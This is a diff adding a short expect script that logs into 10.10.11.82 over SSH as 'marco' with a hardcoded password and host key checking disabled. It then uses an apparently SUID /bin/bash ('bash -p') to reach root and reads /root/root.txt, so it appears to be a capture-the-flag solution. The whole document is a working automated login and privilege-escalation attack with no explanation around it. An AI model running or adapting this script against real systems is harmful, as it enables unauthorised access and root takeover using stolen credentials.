@@ -1,0 +1,41 @@
+#!/usr/bin/expect -f
+
+set timeout 60
+set target "10.10.11.82"
+set user "marco"
+set password "sweetangelbabylove"
+
+spawn ssh -o StrictHostKeyChecking=no ${user}@${target}
+
+expect {
+    "password:" {
+        send "${password}\r"
+        exp_continue
+    }
+    "$ " {
+        send "ls -la /bin/bash\r"
+        expect "$ "
+
+        send "/bin/bash -p\r"
+        expect "#"
+
+        send "id\r"
+        expect "#"
+
+        send "whoami\r"
+        expect "#"
+
+        send "cat /root/root.txt\r"
+        expect "#"
+
+        send "ls -la /root\r"
+        expect "#"
+
+        send "exit\r"
+        expect "$ "
+
+        send "exit\r"
+    }
+}
+
+expect eof
